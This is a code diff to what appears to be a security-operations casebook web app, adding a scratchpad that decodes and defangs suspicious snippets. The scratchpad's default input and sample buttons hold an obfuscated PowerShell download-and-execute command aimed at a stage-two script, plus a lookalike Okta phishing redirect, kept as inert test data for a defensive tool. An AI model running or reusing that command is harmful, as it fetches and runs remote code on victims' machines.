@@ -14,6 +14,7 @@ import {
   ShieldAlert,
   ShieldCheck,
   Sliders,
+  Sparkles,
   Sun,
   User,
   X,
@@ -29,6 +30,7 @@ import { RulesTuningPage } from './pages/RulesTuningPage';
 import type {
   CaseExportPackage,
   CustodyVerification,
+  ScratchpadResult,
   SocRuleItem,
   WorkbenchPayload,
 } from './types/casebook';
@@ -111,6 +113,13 @@ export function App() {
   const [paletteQuery, setPaletteQuery] = useState('');
   const paletteRef = useRef<HTMLDialogElement>(null);
 
+  const [scratchOpen, setScratchOpen] = useState(false);
+  const [scratchInput, setScratchInput] = useState(
+    'p^o^w^e^r^s^h^e^l^l -nop -w hidden -c "I`E`X (New-Object Net.WebClient).DownloadString(\'https%3A%2F%2F203.0.113.88%2Fstage2.ps1\')"',
+  );
+  const [scratchResult, setScratchResult] = useState<ScratchpadResult | null>(null);
+  const scratchRef = useRef<HTMLDialogElement>(null);
+
   const notify = useCallback((msg: string) => setToast(msg), []);
 
   useEffect(() => {
@@ -144,7 +153,8 @@ export function App() {
     sync(custodyRef.current, custodyOpen);
     sync(ingestRef.current, ingestOpen);
     sync(paletteRef.current, paletteOpen);
-  }, [exportOpen, custodyOpen, ingestOpen, paletteOpen]);
+    sync(scratchRef.current, scratchOpen);
+  }, [exportOpen, custodyOpen, ingestOpen, paletteOpen, scratchOpen]);
 
   const refreshRules = useCallback(async () => {
     const rs = await api.getRules();
@@ -272,6 +282,12 @@ export function App() {
       },
     },
     {
+      id: 'act-scratchpad',
+      group: 'Tool',
+      label: 'Open Analyst Quick-Decode & Safe Defang Scratchpad',
+      run: () => setScratchOpen(true),
+    },
+    {
       id: 'act-export',
       group: 'Export',
       label: 'Export Incident Report (.md) & STIX 2.1 Bundle (.json)',
@@ -326,6 +342,9 @@ export function App() {
           <div style={{ display: 'flex', alignItems: 'center', gap: 8, flexWrap: 'wrap' }}>
             <button type="button" className="btn btn-primary" onClick={() => setIngestOpen(true)}>
               <FilePlus2 size={14} /> Analyze Email / Log
+            </button>
+            <button type="button" className="btn" onClick={() => setScratchOpen(true)}>
+              <Sparkles size={14} /> Quick Decode
             </button>
             <button type="button" className="btn" onClick={() => void handleOpenExport()}>
               <FileText size={14} /> Export Report
@@ -445,6 +464,11 @@ export function App() {
                         <User size={12} /> {dossier.case.affected_user} · {dossier.case.host_name}
                       </span>
                       <span className="pill">Status: {dossier.case.status.toUpperCase()}</span>
+                      {dossier.sla && (
+                        <span className="pill pill-brand tabular">
+                          Detected in {dossier.sla.mttd_display} · {dossier.sla.sla_label}
+                        </span>
+                      )}
                     </div>
                     <h1 style={{ margin: '2px 0 6px', fontSize: '1.28rem', fontWeight: 800 }}>
                       {dossier.case.title}
@@ -879,6 +903,161 @@ export function App() {
             </button>
           </div>
         </form>
+      </dialog>
+
+      {/* Analyst Quick-Decode & Safe Defang Scratchpad Modal */}
+      <dialog
+        ref={scratchRef}
+        className="cb-dialog cb-dialog-wide"
+        aria-label="Analyst Quick-Decode and Defang Scratchpad"
+        onClose={() => setScratchOpen(false)}
+        onClick={handleDialogBackdropClick}
+        {...({ closedby: 'any' } as Record<string, string>)}
+      >
+        <div className="dialog-head">
+          <div>
+            <strong style={{ fontSize: '1.02rem' }}>
+              Analyst Quick-Decode &amp; Safe Defang Scratchpad
+            </strong>
+            <div style={{ fontSize: '0.79rem', color: 'var(--muted)' }}>
+              Paste any Base64, URL-encoded redirect, scrambled PowerShell, or raw IP/URL list to
+              unscramble and defang it instantly.
+            </div>
+          </div>
+          <button
+            type="button"
+            className="btn"
+            aria-label="Close scratchpad"
+            onClick={() => setScratchOpen(false)}
+          >
+            <X size={14} />
+          </button>
+        </div>
+
+        <div style={{ padding: 18, display: 'flex', flexDirection: 'column', gap: 12, maxHeight: '72dvh', overflowY: 'auto' }}>
+          <div style={{ display: 'flex', gap: 6, flexWrap: 'wrap' }}>
+            {[
+              [
+                'Scrambled PowerShell',
+                'p^o^w^e^r^s^h^e^l^l -nop -w hidden -c "I`E`X (New-Object Net.WebClient).DownloadString(\'https%3A%2F%2F203.0.113.88%2Fstage2.ps1\')"',
+              ],
+              [
+                'Encoded Redirect Link',
+                'https://click.mail-redirect.example/track?dest=https%3A%2F%2Flogin.okta-auth-proxy.net%2Foauth2%3Fuser%3Ddevon.park%40acme.io',
+              ],
+              [
+                'Raw IPs & Emails',
+                'Check 198.51.100.42, 167.89.101.45, and sender payroll-desk@acrne-corp.com',
+              ],
+            ].map(([lbl, sample]) => (
+              <button
+                key={lbl}
+                type="button"
+                className="btn"
+                style={{ padding: '4px 10px', fontSize: '0.76rem' }}
+                onClick={async () => {
+                  setScratchInput(sample);
+                  const res = await api.decodeScratchpad(sample);
+                  setScratchResult(res);
+                }}
+              >
+                Try: {lbl}
+              </button>
+            ))}
+          </div>
+
+          <textarea
+            className="textarea mono"
+            rows={4}
+            value={scratchInput}
+            onChange={(e) => setScratchInput(e.target.value)}
+            aria-label="Suspicious snippet to decode and defang"
+          />
+
+          <div style={{ display: 'flex', justifyContent: 'flex-end' }}>
+            <button
+              type="button"
+              className="btn btn-primary"
+              onClick={async () => {
+                try {
+                  const res = await api.decodeScratchpad(scratchInput);
+                  setScratchResult(res);
+                } catch (err) {
+                  notify(err instanceof Error ? err.message : 'Decode failed');
+                }
+              }}
+            >
+              <Sparkles size={14} /> Unscramble &amp; Defang
+            </button>
+          </div>
+
+          {scratchResult && (
+            <div style={{ display: 'grid', gap: 10 }}>
+              <div className="soft-box">
+                <div style={{ display: 'flex', justifyContent: 'space-between', alignItems: 'center', gap: 8, flexWrap: 'wrap' }}>
+                  <strong>Decoded / Unscrambled Text</strong>
+                  <div style={{ display: 'flex', gap: 5, flexWrap: 'wrap' }}>
+                    {scratchResult.transforms_applied.map((tr) => (
+                      <span key={tr} className="pill pill-brand mono">
+                        {tr}
+                      </span>
+                    ))}
+                  </div>
+                </div>
+                <pre className="code-box">{scratchResult.decoded_text}</pre>
+              </div>
+
+              {scratchResult.defanged_iocs.length > 0 && (
+                <div className="soft-box">
+                  <strong>Safe-to-Copy Extracted Indicators ({scratchResult.defanged_iocs.length})</strong>
+                  <div style={{ display: 'grid', gap: 6 }}>
+                    {scratchResult.defanged_iocs.map((item, idx) => (
+                      <div
+                        key={idx}
+                        style={{
+                          padding: '8px 10px',
+                          borderRadius: 9,
+                          background: 'var(--surface)',
+                          border: '1px solid var(--border)',
+                          display: 'flex',
+                          justifyContent: 'space-between',
+                          alignItems: 'center',
+                          gap: 8,
+                          flexWrap: 'wrap',
+                        }}
+                      >
+                        <div style={{ minWidth: 0 }}>
+                          <span className="pill mono" style={{ marginRight: 6 }}>
+                            {item.ioc_type}
+                          </span>
+                          <strong className="mono" style={{ fontSize: '0.82rem' }}>
+                            {item.defanged_value}
+                          </strong>
+                          {item.owner_summary && (
+                            <div style={{ fontSize: '0.78rem', color: 'var(--muted)', marginTop: 2 }}>
+                              Owner: {item.owner_summary}
+                            </div>
+                          )}
+                        </div>
+                        <button
+                          type="button"
+                          className="btn"
+                          style={{ padding: '4px 9px', fontSize: '0.75rem' }}
+                          onClick={() => {
+                            void navigator.clipboard.writeText(item.defanged_value);
+                            notify(`Copied ${item.defanged_value}`);
+                          }}
+                        >
+                          <Copy size={12} /> Copy
+                        </button>
+                      </div>
+                    ))}
+                  </div>
+                </div>
+              )}
+            </div>
+          )}
+        </div>
       </dialog>
 
       {/* Quick Search ⌘K */}
